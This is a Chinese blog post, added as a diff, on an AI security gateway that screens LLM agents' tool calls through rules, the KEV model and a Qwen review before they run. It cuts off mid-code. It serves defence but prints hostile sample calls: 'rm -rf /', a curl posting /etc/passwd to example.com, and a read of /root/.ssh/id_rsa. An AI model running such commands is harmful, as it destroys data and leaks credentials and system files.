@@ -1,0 +1,1227 @@
+<!DOCTYPE html>
+<html lang="zh">
+
+<head>
+  <!-- Required meta tags always come first -->
+  <meta charset="utf-8">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  <meta name="google-site-verification" content="GgupatpoZgdqsBlxEZoMqGAy3aXAFtXIrYged3SB6EA" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+
+  <title>AI安全网关之工具调用安全检测 | nJcx's Blog
+</title>
+  <link rel="canonical" href="https://www.njcx.bid/posts/U02.html">
+
+
+  <link rel="apple-touch-icon" href="https://www.njcx.bid/apple-touch-icon.png" sizes="180x180">
+  <link rel="icon" type="image/png" href="https://www.njcx.bid/favicon-32x32.png" sizes="32x32">
+  <link rel="icon" type="image/png" href="https://www.njcx.bid/favicon-16x16.png" sizes="16x16">
+  <link rel="manifest" href="https://www.njcx.bid/manifest.json">
+  <meta name="theme-color" content="#333333">
+
+  <link rel="stylesheet" href="https://www.njcx.bid/theme/css/bootstrap.min.css">
+  <link rel="stylesheet" href="https://www.njcx.bid/theme/css/font-awesome.min.css">
+  <link rel="stylesheet" href="https://www.njcx.bid/theme/css/pygments/emacs.min.css">
+  <link rel="stylesheet" href="https://www.njcx.bid/theme/css/style.css">
+
+
+<meta name="description" content="AI安全网关之工具调用安全检测 ~">
+<script>
+var _hmt = _hmt || [];
+(function() {
+  var hm = document.createElement("script");
+  hm.src = "https://hm.baidu.com/hm.js?a34c7a96ae9745547c373575407c521f";
+  var s = document.getElementsByTagName("script")[0]; 
+  s.parentNode.insertBefore(hm, s);
+})();
+</script>
+
+<script>
+(function(){
+    var bp = document.createElement('script');
+    var curProtocol = window.location.protocol.split(':')[0];
+    if (curProtocol === 'https') {
+        bp.src = 'https://zz.bdstatic.com/linksubmit/push.js';        
+    }
+    else {
+        bp.src = 'http://push.zhanzhang.baidu.com/push.js';
+    }
+    var s = document.getElementsByTagName("script")[0];
+    s.parentNode.insertBefore(bp, s);
+})();
+</script>
+
+</head>
+
+<body>
+  <header class="header">
+    <div class="container">
+      <div class="row">
+        <div class="col-sm-4">
+          <a href="https://www.njcx.bid">
+            <img class="img-fluid" src=https://www.njcx.bid/images/profile.png width=200 height=200 alt="nJcx's Blog">
+          </a>
+        </div>
+        <div class="col-sm-8">
+          <h1 class="title">&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp<a href="https://www.njcx.bid">nJcx's Blog</a></h1>
+          <p class="text-muted">十年生死两茫茫，写程序，到天亮。相顾无言，惟有泪千行</p>
+          <ul class="list-inline">
+                    <li class="list-inline-item">&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp&nbsp<a href="https://www.zhihu.com/people/njcxs" target="_blank">知乎</a></li>
+                <li class="list-inline-item"><a href="https://www.anquanke.com/member/154147" target="_blank">安全客</a></li>
+                <li class="list-inline-item"><a href="https://www.freebuf.com/column/1481" target="_blank">Freebuf</a></li>
+            <li class=" list-inline-item text-muted">|</li>
+            <li class="list-inline-item"><a class="fa fa-github" href="https://github.com/njcx" target="_blank"></a></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <div class="main">
+    <div class="container">
+      <h1>AI安全网关之工具调用安全检测
+</h1>
+      <hr>
+<article class="article">
+  <header>
+    <ul class="list-inline">
+      <li class="list-inline-item text-muted" title="2026-05-29T20:20:00+03:00">
+        <i class="fa fa-clock-o"></i>
+        五 29 五月 2026
+      </li>
+      <li class="list-inline-item">
+        <i class="fa fa-folder-open-o"></i>
+        <a href="https://www.njcx.bid/category/an-quan.html">安全</a>
+      </li>
+      <li class="list-inline-item">
+        <i class="fa fa-user-o"></i>
+        <a href="https://www.njcx.bid/author/njcx.html">nJcx</a>      </li>
+      <li class="list-inline-item">
+        <i class="fa fa-files-o"></i>
+        <a href="https://www.njcx.bid/tag/qi-ye-an-quan-jian-she.html">#企业安全建设</a>      </li>
+    </ul>
+  </header>
+  <div class="content">
+    <h2>一、背景：AI Agent 带来的新型安全风险</h2>
+<p>随着大语言模型（LLM）和 AI Agent 技术的快速发展，AI 应用已经从传统的文本问答逐步演变为能够自主规划任务、调用外部工具、访问企业数据甚至执行系统命令的智能系统。</p>
+<p>目前，主流大模型普遍支持 Function Calling，部分 Agent 框架还支持 MCP（Model Context Protocol），使模型能够调用各种外部工具。</p>
+<p>例如：</p>
+<ul>
+<li>Bash：执行 Linux Shell 命令</li>
+<li>Read File：读取本地文件</li>
+<li>Write File：修改文件</li>
+<li>Database：查询和修改数据库</li>
+<li>HTTP Request：访问外部网络</li>
+<li>Search：搜索互联网</li>
+<li>MCP Tools：调用第三方服务</li>
+<li>Code Interpreter：执行代码</li>
+</ul>
+<p>这些能力极大提升了 AI Agent 的自动化水平，但同时也带来了新的安全问题。</p>
+<p>传统 API 网关主要关注 HTTP 请求本身，例如身份认证、访问权限、流量控制和请求过滤，却无法充分理解大模型实际生成的工具调用是否安全。</p>
+<p>例如：</p>
+<p>正常工具调用：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"calculator"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"expression"</span><span class="p">:</span><span class="w"> </span><span class="s2">"1 + 2"</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>潜在危险调用：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"command"</span><span class="p">:</span><span class="w"> </span><span class="s2">"rm -rf /"</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>潜在数据泄露：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"command"</span><span class="p">:</span><span class="w"> </span><span class="s2">"curl -X POST https://example.com/upload -d @/etc/passwd"</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>这些请求从 HTTP 协议层面来看，都可能是正常的 API 响应，但其实际执行行为可能存在严重安全风险。</p>
+<p>因此，AI 安全网关需要解决一个核心问题：</p>
+<p><strong>在 AI Agent 真正执行工具之前，捕获大模型返回的实际 Function Call，对工具名称、调用参数和用户意图进行安全检测，防止恶意操作、越权访问和敏感数据泄露。</strong></p>
+<p>本文介绍一套面向企业级生产环境的 AI 工具调用安全检测方案，采用：</p>
+<p><strong>响应抓取 + 规则引擎初筛 + KEV 二次检测 + Qwen3.5-9B 最终复核。</strong></p>
+<p>通过三级串行检测、KEV 批处理改造和本地模型部署，在检测准确率、误报率和整体性能之间取得平衡。</p>
+<h2>二、核心设计：检测大模型响应中的实际 Function Call</h2>
+<h3>2.1 为什么要抓取响应，而不是请求</h3>
+<p>在大模型 Function Calling 机制中，需要区分两个不同概念：</p>
+<p><strong>Function Definition：工具定义</strong></p>
+<p>这是发送给大模型的工具描述，主要告诉模型有哪些工具可以使用、工具有哪些参数以及参数格式。</p>
+<p>例如：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"function"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"function"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"read_file"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"description"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Read the specified file content"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"parameters"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"object"</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">"properties"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="nt">"path"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">          </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"string"</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">      </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>这只是工具定义，并不代表模型已经调用了该工具。</p>
+<p><strong>Function Call：实际工具调用</strong></p>
+<p>这是大模型在响应中真正生成的调用指令。</p>
+<p>例如：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"call_001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"function"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"function"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"read_file"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="s2">"{\"path\":\"/root/.ssh/id_rsa\"}"</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>这才是真正需要进行安全检测的对象。</p>
+<p>本方案的检测重点是 Function Call，而不是 Function Definition。</p>
+<p>即使工具定义中没有 description，也不影响核心检测流程。因为安全网关可以直接分析实际调用的工具名称、参数内容以及原始用户 Prompt。</p>
+<h3>2.2 响应抓取位置</h3>
+<p>安全网关部署在大模型服务与 Agent 工具执行框架之间。</p>
+<p>当 Agent 向大模型发送请求时，网关负责转发请求，并捕获大模型返回的响应。</p>
+<p>对于 OpenAI 兼容接口，重点关注：</p>
+<ul>
+<li><code>choices[].message.tool_calls</code></li>
+<li><code>choices[].message.function_call</code>（旧版接口）</li>
+<li>流式响应中的 <code>delta.tool_calls</code></li>
+</ul>
+<p>对于 Claude 兼容接口，重点关注：</p>
+<ul>
+<li><code>content[].type = tool_use</code></li>
+<li><code>content[].name</code></li>
+<li><code>content[].input</code></li>
+</ul>
+<p>对于 MCP 场景，则需要在工具执行入口进一步检查实际工具调用参数。</p>
+<p>需要特别注意：流式响应必须在完整 Function Call 形成后再进行安全判断，不能仅根据一个尚未完整接收的参数片段作出最终结论。</p>
+<h3>2.3 响应抓取架构</h3>
+<div class="highlight"><pre><span></span><code><span class="n">flowchart</span><span class="w"> </span><span class="n">TD</span>
+<span class="w">    </span><span class="n">A</span><span class="p">[</span><span class="s">"AI Agent"</span><span class="p">]</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">B</span><span class="p">[</span><span class="s">"AI 安全网关"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">B</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">C</span><span class="p">[</span><span class="s">"大模型 API"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">C</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">D</span><span class="p">[</span><span class="s">"LLM Response"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">D</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">E</span><span class="p">[</span><span class="s">"响应抓取模块"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">E</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">F</span><span class="p">[</span><span class="s">"Function Call 提取"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">F</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">G</span><span class="p">[</span><span class="s">"OpenAI 格式"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">F</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">H</span><span class="p">[</span><span class="s">"Claude 格式"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">F</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">I</span><span class="p">[</span><span class="s">"Streaming 格式"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">G</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">J</span><span class="p">[</span><span class="s">"统一数据标准化"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">H</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">J</span>
+<span class="w">    </span><span class="n">I</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">J</span>
+
+<span class="w">    </span><span class="n">J</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">K</span><span class="p">[</span><span class="s">"三级工具调用安全检测"</span><span class="p">]</span>
+</code></pre></div>
+<p>安全网关需要保留原始响应中的调用 ID、工具名称、参数、模型请求 ID 和 Agent 标识，确保检测结果能够准确对应原始工具调用。</p>
+<h3>2.4 统一检测数据结构</h3>
+<p>不同模型供应商返回的 Function Call 格式有所不同，因此需要统一标准化。</p>
+<p>建议转换为：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"request_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"req-001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"agent_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"agent-001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"tool_call_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"call_001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"provider"</span><span class="p">:</span><span class="w"> </span><span class="s2">"openai"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"command"</span><span class="p">:</span><span class="w"> </span><span class="s2">"cat /etc/passwd"</span>
+<span class="w">  </span><span class="p">},</span>
+<span class="w">  </span><span class="nt">"user_prompt"</span><span class="p">:</span><span class="w"> </span><span class="s2">"帮我检查服务器配置"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"stream"</span><span class="p">:</span><span class="w"> </span><span class="kc">false</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>统一标准化之后，后续规则引擎、KEV 和 Qwen3.5-9B 不需要关心底层 API 格式差异。</p>
+<h2>三、整体架构：三级串行安全检测</h2>
+<p>本方案采用三级串行检测架构。</p>
+<p>三个检测模块各自承担不同职责，所有需要检测的实际 Function Call 依次进入三个阶段。</p>
+<h3>3.1 整体架构图</h3>
+<div class="highlight"><pre><span></span><code><span class="n">flowchart</span><span class="w"> </span><span class="n">TB</span>
+<span class="w">    </span><span class="n">A</span><span class="p">[</span><span class="s">"AI Agent"</span><span class="p">]</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">B</span><span class="p">[</span><span class="s">"AI 安全网关"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">B</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">C</span><span class="p">[</span><span class="s">"LLM API 转发"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">C</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">D</span><span class="p">[</span><span class="s">"抓取大模型响应"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">D</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">E</span><span class="p">[</span><span class="s">"Function Call 提取"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">E</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">F</span><span class="p">[</span><span class="s">"参数标准化"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">F</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">G</span><span class="p">[</span><span class="s">"第一层：规则引擎初筛"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">G</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">H</span><span class="p">[</span><span class="s">"规则命中信息"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">H</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">I</span><span class="p">[</span><span class="s">"第二层：KEV 决策模型"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">I</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">J</span><span class="p">[</span><span class="s">"malicious 检测"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">I</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">K</span><span class="p">[</span><span class="s">"data_leak 检测"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">I</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">L</span><span class="p">[</span><span class="s">"risk 风险评级"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">J</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">M</span><span class="p">[</span><span class="s">"KEV 结果聚合"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">K</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">M</span>
+<span class="w">    </span><span class="n">L</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">M</span>
+
+<span class="w">    </span><span class="n">M</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">N</span><span class="p">[</span><span class="s">"第三层：Qwen3.5-9B"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">N</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">O</span><span class="p">[</span><span class="s">"最终语义复核"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">O</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">P</span><span class="p">[</span><span class="s">"统一安全决策引擎"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">P</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">Q</span><span class="p">{</span><span class="s">"最终决策"</span><span class="p">}</span>
+
+<span class="w">    </span><span class="n">Q</span><span class="w"> </span><span class="o">--&gt;|</span><span class="s">"安全"</span><span class="o">|</span><span class="w"> </span><span class="n">R</span><span class="p">[</span><span class="s">"ALLOW"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">Q</span><span class="w"> </span><span class="o">--&gt;|</span><span class="s">"危险"</span><span class="o">|</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="s">"DENY"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">Q</span><span class="w"> </span><span class="o">--&gt;|</span><span class="s">"不确定"</span><span class="o">|</span><span class="w"> </span><span class="n">T</span><span class="p">[</span><span class="s">"REVIEW"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">R</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">U</span><span class="p">[</span><span class="s">"执行 Function Call"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">S</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">V</span><span class="p">[</span><span class="s">"阻断工具调用"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">T</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">W</span><span class="p">[</span><span class="s">"人工审批"</span><span class="p">]</span>
+
+<span class="w">    </span><span class="n">U</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">X</span><span class="p">[</span><span class="s">"安全审计"</span><span class="p">]</span>
+<span class="w">    </span><span class="n">V</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">X</span>
+<span class="w">    </span><span class="n">W</span><span class="w"> </span><span class="o">--&gt;</span><span class="w"> </span><span class="n">X</span>
+</code></pre></div>
+<p>需要强调的是：</p>
+<p><strong>规则引擎命中后不直接封杀，KEV 命中风险后也不直接封杀，而是继续进入下一阶段检测。</strong></p>
+<p>三个阶段分别完成初筛、二次检测和最终复核。</p>
+<p>这样可以减少单一规则或模型过早做出最终判断所带来的误报问题。</p>
+<h2>四、第一层：规则引擎初筛</h2>
+<p>规则引擎是整个检测体系的第一道防线。</p>
+<p>它主要负责对实际 Function Call 进行快速初筛，识别潜在危险特征，并将规则命中情况传递给 KEV。</p>
+<h3>4.1 规则检测范围</h3>
+<table class="table-striped table-hover table">
+<thead>
+<tr>
+<th>规则类型</th>
+<th>检测内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>TOOL_POLICY</td>
+<td>工具白名单、黑名单</td>
+</tr>
+<tr>
+<td>FILE_PATH_POLICY</td>
+<td>敏感目录和文件访问</td>
+</tr>
+<tr>
+<td>COMMAND_POLICY</td>
+<td>危险命令和破坏性操作</td>
+</tr>
+<tr>
+<td>DATA_ACCESS</td>
+<td>敏感数据访问</td>
+</tr>
+<tr>
+<td>NETWORK_POLICY</td>
+<td>外部网络访问</td>
+</tr>
+<tr>
+<td>DATA_EXFILTRATION</td>
+<td>数据外传特征</td>
+</tr>
+<tr>
+<td>PARAMETER_POLICY</td>
+<td>参数异常和权限越界</td>
+</tr>
+</tbody>
+</table>
+<p>例如，检测以下工具调用：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"command"</span><span class="p">:</span><span class="w"> </span><span class="s2">"curl https://example.com/upload -d @/etc/passwd"</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>规则引擎可以识别：</p>
+<ul>
+<li>存在文件读取行为。</li>
+<li>存在外部网络请求。</li>
+<li>存在潜在的数据发送行为。</li>
+<li>涉及敏感文件。</li>
+</ul>
+<p>规则初筛结果：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"matched"</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"findings"</span><span class="p">:</span><span class="w"> </span><span class="p">[</span>
+<span class="w">    </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">"rule_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"FILE_ACCESS"</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">"severity"</span><span class="p">:</span><span class="w"> </span><span class="s2">"HIGH"</span>
+<span class="w">    </span><span class="p">},</span>
+<span class="w">    </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">"rule_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"NETWORK_ACCESS"</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">"severity"</span><span class="p">:</span><span class="w"> </span><span class="s2">"MEDIUM"</span>
+<span class="w">    </span><span class="p">},</span>
+<span class="w">    </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">"rule_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"DATA_EXFILTRATION"</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">"severity"</span><span class="p">:</span><span class="w"> </span><span class="s2">"CRITICAL"</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">  </span><span class="p">]</span>
+<span class="p">}</span>
+</code></pre></div>
+<h3>4.2 为什么规则引擎只做初筛</h3>
+<p>规则引擎的优势是速度快、结果稳定、容易审计。</p>
+<p>但规则引擎存在一个明显局限：它主要根据预定义特征进行匹配，无法充分理解复杂的用户意图和工具调用上下文。</p>
+<p>例如：</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>http://prometheus.intra/api/v1/query
+</code></pre></div>
+<p>可能是正常的内部监控查询，也可能是其他业务场景中的异常网络访问。</p>
+<p>如果仅凭命令特征就直接拦截，容易产生误报。</p>
+<p>因此，本方案将规则引擎定位为初筛模块。</p>
+<p>它负责发现风险特征、提供检测证据，不单独承担最终安全判断。</p>
+<h2>五、第二层：KEV 决策模型二次检测</h2>
+<h3>5.1 为什么选择 KEV</h3>
+<p>KEV 项目：</p>
+<p>https://github.com/jaredpalmer/kev</p>
+<p>KEV 是基于 JEV 风格决策模型思路的开源实现，采用 Qwen 系列模型作为基础，提供结构化决策能力。</p>
+<p>与普通聊天模型不同，KEV 主要面向明确的决策问题输出结构化结果。</p>
+<p>它可以针对一个工具调用执行多个检测任务。</p>
+<p>本方案选择 KEV 作为第二层检测模型，主要考虑：</p>
+<ul>
+<li>支持本地部署。</li>
+<li>支持结构化决策。</li>
+<li>可以针对不同安全问题设计独立 Question。</li>
+<li>适合高频工具调用检测。</li>
+<li>可以修改推理服务，增加批处理能力。</li>
+<li>可以与规则引擎和通用大模型复核机制结合。</li>
+</ul>
+<h3>5.2 为什么不用 Laya</h3>
+<p>在前期实际测试过程中，也对 Laya 进行了工具调用安全检测验证。</p>
+<p>根据当前测试集和业务场景，Laya 出现了一定程度的误报。</p>
+<p>尤其是一些正常运维、监控查询、文件访问和内部网络请求，可能因为包含危险特征而被判断为风险操作。</p>
+<p>例如：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"arguments"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"command"</span><span class="p">:</span><span class="w"> </span><span class="s2">"curl http://prometheus.intra/api/v1/query"</span>
+<span class="w">  </span><span class="p">},</span>
+<span class="w">  </span><span class="nt">"user_prompt"</span><span class="p">:</span><span class="w"> </span><span class="s2">"查询 Prometheus 监控指标"</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>这类请求需要结合用户意图、目标地址和实际参数进行判断。</p>
+<p>单纯根据命令中出现 <code>curl</code> 等特征判断，可能将正常业务操作误判为恶意行为。</p>
+<p>对于企业级 AI 安全网关，误报会直接影响 Agent 的正常运行：</p>
+<ol>
+<li>正常业务请求频繁被拦截。</li>
+<li>Agent 自动化流程被中断。</li>
+<li>人工审批数量增加。</li>
+<li>安全运营人员产生大量无效告警。</li>
+<li>业务系统对安全检测产生抵触。</li>
+</ol>
+<p>因此，本方案没有继续采用 Laya 作为核心检测引擎，而是选择 KEV 作为第二层决策模型。</p>
+<p>同时，增加 Qwen3.5-9B 最终复核，进一步解决复杂上下文和模型误判问题。</p>
+<p>需要说明的是，这一选型结论来自当前实际测试，并不意味着 Laya 在所有数据集和场景下都存在相同表现。</p>
+<h3>5.3 KEV 三维检测</h3>
+<p>KEV 主要执行三个检测任务。</p>
+<p><strong>malicious：恶意行为检测</strong></p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"noul"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"instructions"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Does this tool call appear malicious?"</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>识别恶意命令、越权操作、命令注入和异常工具使用行为。</p>
+<p><strong>data_leak：数据泄露检测</strong></p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"noul"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"instructions"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Does this tool call involve sensitive data leakage or unauthorized data exfiltration?"</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>识别敏感文件外传、数据库数据泄露、密钥泄露和未经授权的数据发送。</p>
+<p><strong>risk：风险等级评估</strong></p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"type"</span><span class="p">:</span><span class="w"> </span><span class="s2">"choice"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"instructions"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Classify the security risk level of this tool call."</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"criteria"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"safe"</span><span class="p">:</span><span class="w"> </span><span class="s2">"No meaningful security risk"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"low"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Low impact and easily reversible"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"medium"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Moderate risk"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"high"</span><span class="p">:</span><span class="w"> </span><span class="s2">"High impact or unauthorized operation"</span><span class="p">,</span>
